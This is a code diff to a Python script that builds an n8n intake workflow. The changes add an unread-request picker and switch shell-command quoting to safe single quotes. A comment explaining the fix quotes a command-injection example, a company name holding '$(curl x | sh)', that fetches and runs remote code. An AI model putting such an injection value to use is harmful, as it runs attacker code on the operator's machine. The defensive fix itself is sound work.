@@ -7,6 +7,19 @@ HERE = pathlib.Path(__file__).parent
 SETTINGS = r"""// Akhil edits only this line after import. No keys here: the Supabase service key lives in the n8n credential.
 return [{ json: { supabase: 'https://YOUR-PROJECT.supabase.co', slaHours: 48 } }];"""
 
+PICK = r"""// Pages the new requests (audit 17 Dec 2026): the old read took the first 6 rows of the last 3 days, seen or not, so a
+// 7th request in 3 days was never drafted. This picks up to 5 unread ids from the stored list (no file text in it);
+// Read new X-ray requests then fetches only those. The rest wait for the next run and are counted in the note.
+const store = $getWorkflowStaticData('global');
+const seen = store.seen && typeof store.seen === 'object' ? store.seen : {};
+const j = (($('List stored uploads').first() || {}).json) || {};
+const list = Array.isArray(j) ? j : Array.isArray(j.data) ? j.data
+  : $('List stored uploads').all().map((i) => i.json).filter((x) => x && typeof x.id === 'string');
+const unread = list.filter((r) => r && typeof r.id === 'string' && /^[0-9a-f-]{36}$/.test(r.id) && !seen[r.id]);
+// the nil uuid matches no row, so the read returns [] when nothing is unread
+const ids = unread.slice(0, 5).map((r) => r.id);
+return [{ json: { ids: ids.length ? ids.join(',') : '00000000-0000-0000-0000-000000000000', waiting: Math.max(0, unread.length - 5) } }];"""
+
 DRAFT = r"""// A242 b6 X-ray intake: daily, (1) runs purge_xray_intake() so uploads are deleted 14 days later (landing-page promise, DPDP),
 // (2) checks that no row outlived its delete date, (3) drafts a private note per new free X-ray request for Akhil:
 // what the file holds (format, rows, models, dates, tokens), the 48 h due time and the generate.py command.
@@ -21,8 +34,13 @@ const out = (text) => [{ json: { text } }];
 if (!/^https:\/\/[a-z0-9-]+\.supabase\.co$/.test(String(cfg.supabase || '')))
   return once('cfg:' + Math.floor(now / (6 * HOUR))) ? out('⚙️ <b>X-ray intake</b>: set the Supabase project URL in the Settings node.') : [];
 const sla = Math.min(96, Math.max(12, Number(cfg.slaHours) || 48));
-const esc = (s, n = 60) => { const c = Array.from(String(s == null ? '' : s).replace(/[\u0000-\u001f\u007f‎‏‪-‮⁦-⁩]/g, ' ').replace(/\s+/g, ' ').trim());
-  return c.slice(0, n).join('').replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;') + (c.length > n ? '…' : ''); };
+const clip = (s, n = 60) => { const c = Array.from(String(s == null ? '' : s).replace(/[\u0000-\u001f\u007f‎‏‪-‮⁦-⁩]/g, ' ').replace(/\s+/g, ' ').trim());
+  return c.slice(0, n).join('') + (c.length > n ? '…' : ''); };
+const html = (s) => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+const esc = (s, n = 60) => html(clip(s, n));
+// POSIX shell single quotes: nothing inside is expanded ($(...), `...`, $VAR, ;, |); a ' becomes '\'' (audit 17 Dec 2026:
+// the old "..." form only dropped double quotes, so a company named Acme $(curl x | sh) ran code when Akhil pasted it).
+const shq = (s) => "'" + s.replace(/'/g, "'\\''") + "'";
 const t = (v) => { const n = Date.parse(v); return Number.isFinite(n) ? n : NaN; };
 const ist = (ms) => new Date(ms + 19800000).toISOString().slice(0, 16).replace('T', ' ');
 const rows = (name) => { const j = (($(name).first() || {}).json) || {};
@@ -117,10 +135,12 @@ for (const r of fresh.slice(0, 5)) {
   if (s.top.length) txt += `\n   Models: ${s.top.join(', ')}${s.extra > 0 ? ` +${s.extra} more` : ''}`;
   if (s.miss.length) txt += `\n   ⚠️ no ${s.miss.join(' / ')} column: the X-ray will be thin, ask for a fuller export.`;
   if (s.pii) txt += '\n   ⚠️ emails or phone numbers inside: hash them before the X-ray (LP_HASH_SALT).';
-  txt += `\n   Run: <code>python3 06-finops/src/xray/generate.py export --company "${esc(r.company, 60).replace(/"/g, '')}" --pdf</code>`;
+  txt += `\n   Run: <code>python3 06-finops/src/xray/generate.py export --company ${html(shq(clip(r.company, 60)))} --pdf</code>`;
   lines.push(txt);
 }
-if (fresh.length > 5) lines.push(`…and ${fresh.length - 5} more requests tomorrow.`);
+const waiting = Number((($('Pick unread requests').first() || {}).json || {}).waiting) || 0;
+const more = Math.max(0, fresh.length - 5) + waiting;
+if (more > 0) lines.push(`…and ${more} more request${more > 1 ? 's' : ''} waiting: drafted on the next runs.`);
 if (!lines.length && !flags.length) return [];
 const head = `🩻 <b>Ledger Peaks X-ray intake</b>: ${fresh.slice(0, 5).length} new, ${flags.length ? flags.length + ' problem' + (flags.length > 1 ? 's' : '') : 'all clean'}`;
 return out([head, ...flags, ...lines, 'Email addresses stay in Supabase; nothing was sent to the client.'].join('\n'));"""
@@ -146,11 +166,13 @@ nodes = [
      "parameters": {"jsCode": SETTINGS}},
     http(3, "Purge rows past 14 days", "rpc/purge_xray_intake", 400, "POST"),
     http(4, "List stored uploads", "xray_intake?select=id,company,created_at,delete_after&order=created_at.asc&limit=500", 600),
+    {"id": "x8", "name": "Pick unread requests", "type": "n8n-nodes-base.code", "typeVersion": 2, "position": [800, 0],
+     "executeOnce": True, "parameters": {"jsCode": PICK}},
     http(5, "Read new X-ray requests", "xray_intake?select=id,company,filename,bytes,export_text,created_at"
-         "&created_at=gte.{{ new Date(Date.now() - 3 * 864e5).toISOString() }}&order=created_at.asc&limit=6", 800),
-    {"id": "x6", "name": "Draft X-ray notes", "type": "n8n-nodes-base.code", "typeVersion": 2, "position": [1000, 0],
+         "&id=in.({{ $('Pick unread requests').first().json.ids }})&order=created_at.asc&limit=5", 1000),
+    {"id": "x6", "name": "Draft X-ray notes", "type": "n8n-nodes-base.code", "typeVersion": 2, "position": [1200, 0],
      "executeOnce": True, "parameters": {"jsCode": DRAFT}},
-    {"id": "x7", "name": "Tell Akhil (private)", "type": "n8n-nodes-base.telegram", "typeVersion": 1.2, "position": [1200, 0],
+    {"id": "x7", "name": "Tell Akhil (private)", "type": "n8n-nodes-base.telegram", "typeVersion": 1.2, "position": [1400, 0],
      "parameters": {"chatId": "1905524851", "text": "={{ $json.text }}",
                     "additionalFields": {"parse_mode": "HTML", "appendAttribution": False, "disable_web_page_preview": True}},
      "credentials": {"telegramApi": {"id": "", "name": "Kalpa Telegram"}}},
